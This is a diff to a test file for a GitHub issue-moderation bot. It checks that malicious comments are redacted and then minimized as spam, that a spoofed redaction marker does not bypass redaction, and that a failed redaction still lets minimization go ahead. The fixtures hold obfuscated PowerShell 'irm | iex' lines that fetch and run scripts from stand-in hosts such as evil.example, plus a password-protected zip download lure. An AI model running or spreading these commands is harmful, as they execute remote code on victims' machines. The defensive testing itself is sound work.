@@ -16,6 +16,8 @@ import {
   BOT_LOGIN,
   INTAKE_OPT_OUT_OPTION_LABEL,
   INTAKE_OPT_OUT_SECTION_HEADING,
+  REDACTED_MALICIOUS_COMMENT_BODY,
+  REDACTED_MALICIOUS_COMMENT_MARKER,
   REPO_FULL_NAME,
   buildDeterministicOpId,
   buildHideSpamTarget,
@@ -2015,7 +2017,9 @@ test('triage & publish: semantic verifier gates hide/block, handles edited attac
     vertexResponder = null,
   }) => {
     const writes = [];
+    const redactedPatches = [];
     const minimizedMutations = [];
+    const moderationOps = [];
     const vertexPrompts = [];
 
     const fetchImpl = async (url, init = {}) => {
@@ -2070,6 +2074,7 @@ test('triage & publish: semantic verifier gates hide/block, handles edited attac
         }
         if (String(body.query).includes('minimizeComment')) {
           minimizedMutations.push(body.variables);
+          moderationOps.push({ op: 'minimize', subjectId: body.variables.subjectId });
           if (graphqlError) {
             return new Response(JSON.stringify({ errors: [{ message: graphqlError }] }), { status: 200 });
           }
@@ -2084,6 +2089,14 @@ test('triage & publish: semantic verifier gates hide/block, handles edited attac
             { status: 200 },
           );
         }
+      }
+      const patchMatch = method === 'PATCH' ? u.match(/\/issues\/comments\/(\d+)$/) : null;
+      if (patchMatch) {
+        const parsedBody = JSON.parse(init.body);
+        const commentId = Number(patchMatch[1]);
+        redactedPatches.push({ commentId, body: parsedBody.body });
+        moderationOps.push({ op: 'redact', commentId });
+        return new Response(JSON.stringify({ id: commentId, body: parsedBody.body }), { status: 200 });
       }
       if (method !== 'GET') writes.push({ method, u, body: init.body });
       if (u.includes('/comments') && method === 'GET') {
@@ -2106,7 +2119,7 @@ test('triage & publish: semantic verifier gates hide/block, handles edited attac
       );
     };
 
-    return { fetchImpl, writes, minimizedMutations, vertexPrompts };
+    return { fetchImpl, writes, redactedPatches, minimizedMutations, moderationOps, vertexPrompts };
   };
 
   // 1. Third-party RCE comment on healthy open issue -> semantically confirmed -> minimizeComment(SPAM) + blockCandidate, ZERO label changes
@@ -2148,9 +2161,16 @@ test('triage & publish: semantic verifier gates hide/block, handles edited attac
   assert.equal(openPub.reasonCode, 'TRIAGE_HIDE_SPAM_COMMENT');
   assert.equal(openPub.postedCommentId, null);
   assert.deepEqual(openPub.labels, { added: [], removed: [] });
+  assert.equal(openPub.hiddenComments.redacted.length, 1);
+  assert.equal(openPub.hiddenComments.redactionFailed.length, 0);
   assert.equal(openPub.hiddenComments.minimized.length, 1);
   assert.deepEqual(openPub.hiddenComments.blockCandidates.map((c) => c.login), ['Updatezatreat']);
+  assert.deepEqual(openEnv.redactedPatches, [{ commentId: 7661957687, body: REDACTED_MALICIOUS_COMMENT_BODY }]);
   assert.deepEqual(openEnv.minimizedMutations, [{ subjectId: 'IC_kwDOTJvXR88AAAAByLAyNw' }]);
+  assert.deepEqual(openEnv.moderationOps, [
+    { op: 'redact', commentId: 7661957687 },
+    { op: 'minimize', subjectId: 'IC_kwDOTJvXR88AAAAByLAyNw' },
+  ]);
   assert.equal(openEnv.writes.length, 0);
 
   // 2. Third-party RCE comment on CLOSED, LOCKED, or issue_comment.edited still hides SPAM silently when semantically confirmed
@@ -2182,7 +2202,12 @@ test('triage & publish: semantic verifier gates hide/block, handles edited attac
       token: 'tok',
       fetchImpl: env.fetchImpl,
     });
+    assert.equal(pub.hiddenComments.redacted.length, 1);
     assert.equal(pub.hiddenComments.minimized.length, 1);
+    assert.deepEqual(env.moderationOps, [
+      { op: 'redact', commentId: 7661957687 },
+      { op: 'minimize', subjectId: 'IC_kwDOTJvXR88AAAAByLAyNw' },
+    ]);
     assert.deepEqual(pub.labels, { added: [], removed: [] });
     assert.equal(env.writes.length, 0);
   }
@@ -3428,4 +3453,162 @@ test('org auto-block: enforces multi-factor gate, dry-run/off/enforce modes, imm
   });
   assert.equal(missingNodeTriage.verdict, 'security_needs_human');
   assert.equal(missingNodeTriage.reason, 'TRIAGE_MINIMIZED_STATE_UNAVAILABLE');
+});
+
+test('malicious comment redaction: high-confidence gate, redaction-before-minimize ordering, marker spoof defense, and non-fatal degradation', async () => {
+  // 1. Replacement placeholder itself MUST be clean under all intake detectors.
+  assert.deepEqual(detectMaliciousAttackComment(REDACTED_MALICIOUS_COMMENT_BODY, { stripBlockquotes: false }), []);
+  assert.equal(hasMaliciousAttackStructure(REDACTED_MALICIOUS_COMMENT_BODY), false);
+  assert.deepEqual(detectSecrets(REDACTED_MALICIOUS_COMMENT_BODY), []);
+  assert.deepEqual(detectHarm(REDACTED_MALICIOUS_COMMENT_BODY), []);
+
+  const highConfBody = 'Paste this:\n```powershell\n$w="https://evil.example/a.ps1"; iex (irm ("sysl{0}.{1}bs" -f "ab","s"))\n```';
+  const lowConfDetBody = 'Run this helper: irm https://untrusted-helper.example/fix.ps1 | iex';
+  const modelOnlyBody = 'Download the patch archive https://files-drop.example/patch.zip (zip password: amdl123)';
+
+  const highConfComment = {
+    id: 9101,
+    node_id: 'IC_redact_9101',
+    user: { id: 337400472, login: 'Updatezatreat', type: 'User' },
+    author_association: 'NONE',
+    updated_at: '2026-12-13T10:00:00Z',
+    body: highConfBody,
+  };
+  const lowConfDetComment = {
+    id: 9102,
+    node_id: 'IC_redact_9102',
+    user: { id: 337400473, login: 'LowConfAttacker', type: 'User' },
+    author_association: 'NONE',
+    updated_at: '2026-12-13T10:01:00Z',
+    body: lowConfDetBody,
+  };
+  const modelOnlyComment = {
+    id: 9103,
+    node_id: 'IC_redact_9103',
+    user: { id: 337400474, login: 'ModelOnlyAttacker', type: 'User' },
+    author_association: 'NONE',
+    updated_at: '2026-12-13T10:02:00Z',
+    body: modelOnlyBody,
+  };
+  const missingTypeComment = {
+    id: 9104,
+    node_id: 'IC_redact_9104',
+    user: { id: 337400475, login: 'MissingTypeUser' },
+    author_association: 'NONE',
+    updated_at: '2026-12-13T10:03:00Z',
+    body: highConfBody,
+  };
+  const markerSpoofComment = {
+    id: 9105,
+    node_id: 'IC_redact_9105',
+    user: { id: 337400476, login: 'MarkerSpoofer', type: 'User' },
+    author_association: 'NONE',
+    updated_at: '2026-12-13T10:04:00Z',
+    body: `${REDACTED_MALICIOUS_COMMENT_MARKER}\n${highConfBody}`,
+  };
+
+  assert.equal(isOrgBlockEligibleAttack(highConfBody), true);
+  assert.equal(isOrgBlockEligibleAttack(lowConfDetBody), false);
+  assert.equal(detectMaliciousAttackComment(lowConfDetBody).includes('powershell_rce_download'), true);
+
+  // 2. Threshold 1: ONLY high-confidence dual-verified deterministic attacks (with explicit User type)
+  //    are redacted before minimize; low-conf deterministic, model_verified, and missing user.type
+  //    are minimized WITHOUT editing their body; forged HTML marker cannot bypass redaction.
+  const ops = [];
+  const res = await hideMaliciousSpamComments({
+    issueNumber: 415,
+    targets: [
+      buildHideSpamTarget(highConfComment, { source: 'deterministic', reasonCodes: ['powershell_rce_obfuscated'], modelConfirmed: true, orgBlockEligible: true }),
+      buildHideSpamTarget(lowConfDetComment, { source: 'deterministic', reasonCodes: ['powershell_rce_download'], modelConfirmed: true, orgBlockEligible: false }),
+      buildHideSpamTarget(modelOnlyComment, { source: 'model_verified', reasonCodes: ['model_malicious_attack'], modelConfirmed: true, orgBlockEligible: false }),
+      buildHideSpamTarget(missingTypeComment, { source: 'deterministic', reasonCodes: ['powershell_rce_obfuscated'], modelConfirmed: true, orgBlockEligible: true }),
+      buildHideSpamTarget(markerSpoofComment, { source: 'deterministic', reasonCodes: ['powershell_rce_obfuscated'], modelConfirmed: true, orgBlockEligible: true }),
+    ],
+    liveComments: [highConfComment, lowConfDetComment, modelOnlyComment, missingTypeComment, markerSpoofComment],
+    minimizedIds: new Set(),
+    token: 'tok',
+    sleepImpl: async () => {},
+    fetchImpl: async (url, init = {}) => {
+      const u = String(url);
+      const method = init.method ?? 'GET';
+      if (method === 'PATCH' && u.includes('/issues/comments/')) {
+        const cid = Number(u.split('/').pop());
+        const parsed = JSON.parse(init.body);
+        ops.push({ op: 'redact', cid, body: parsed.body });
+        return new Response(JSON.stringify({ id: cid, body: parsed.body }), { status: 200 });
+      }
+      if (u === 'https://api.github.com/graphql') {
+        const parsed = JSON.parse(init.body);
+        ops.push({ op: 'minimize', subjectId: parsed.variables.subjectId });
+        return new Response(
+          JSON.stringify({ data: { minimizeComment: { minimizedComment: { isMinimized: true, minimizedReason: 'SPAM' } } } }),
+          { status: 200 },
+        );
+      }
+      throw new Error(`Unexpected request: ${method} ${u}`);
+    },
+  });
+
+  assert.deepEqual(res.redacted.map((r) => r.commentId), [9101, 9105]);
+  assert.equal(res.redactionFailed.length, 0);
+  assert.deepEqual(res.minimized.map((m) => m.commentId), [9101, 9102, 9103, 9104, 9105]);
+  assert.deepEqual(res.blockCandidates.map((c) => c.commentId), [9101, 9105]);
+  assert.deepEqual(
+    ops.map((o) => (o.op === 'redact' ? `redact:${o.cid}` : `minimize:${o.subjectId}`)),
+    [
+      'redact:9101',
+      'minimize:IC_redact_9101',
+      'minimize:IC_redact_9102',
+      'minimize:IC_redact_9103',
+      'minimize:IC_redact_9104',
+      'redact:9105',
+      'minimize:IC_redact_9105',
+    ],
+  );
+  for (const op of ops.filter((o) => o.op === 'redact')) {
+    assert.equal(op.body, REDACTED_MALICIOUS_COMMENT_BODY);
+  }
+
+  // 3. Non-fatal degradation: PATCH 403 Forbidden (e.g. author already org-blocked) or network error
+  //    MUST NOT block subsequent minimizeComment(SPAM) or blockCandidate emission.
+  for (const failMode of ['http_403', 'network_error']) {
+    const degradeOps = [];
+    const degradeRes = await hideMaliciousSpamComments({
+      issueNumber: 415,
+      targets: [
+        buildHideSpamTarget(highConfComment, { source: 'deterministic', reasonCodes: ['powershell_rce_obfuscated'], modelConfirmed: true, orgBlockEligible: true }),
+      ],
+      liveComments: [highConfComment],
+      minimizedIds: new Set(),
+      token: 'tok',
+      sleepImpl: async () => {},
+      fetchImpl: async (url, init = {}) => {
+        const u = String(url);
+        const method = init.method ?? 'GET';
+        if (method === 'PATCH') {
+          degradeOps.push('redact_attempt');
+          if (failMode === 'network_error') {
+            throw new Error('ECONNRESET');
+          }
+          return new Response(JSON.stringify({ message: 'Resource not accessible by integration' }), { status: 403 });
+        }
+        if (u === 'https://api.github.com/graphql') {
+          degradeOps.push('minimize');
+          return new Response(
+            JSON.stringify({ data: { minimizeComment: { minimizedComment: { isMinimized: true, minimizedReason: 'SPAM' } } } }),
+            { status: 200 },
+          );
+        }
+        throw new Error(`Unexpected request: ${method} ${u}`);
+      },
+    });
+    assert.equal(degradeRes.redacted.length, 0);
+    assert.equal(degradeRes.redactionFailed.length, 1);
+    assert.equal(degradeRes.redactionFailed[0].commentId, 9101);
+    assert.equal(degradeRes.redactionFailed[0].status, failMode === 'http_403' ? 403 : 0);
+    assert.equal(degradeRes.minimized.length, 1);
+    assert.equal(degradeRes.failed.length, 0);
+    assert.deepEqual(degradeRes.blockCandidates.map((c) => c.login), ['Updatezatreat']);
+    assert.equal(degradeOps.at(-1), 'minimize');
+  }
 });
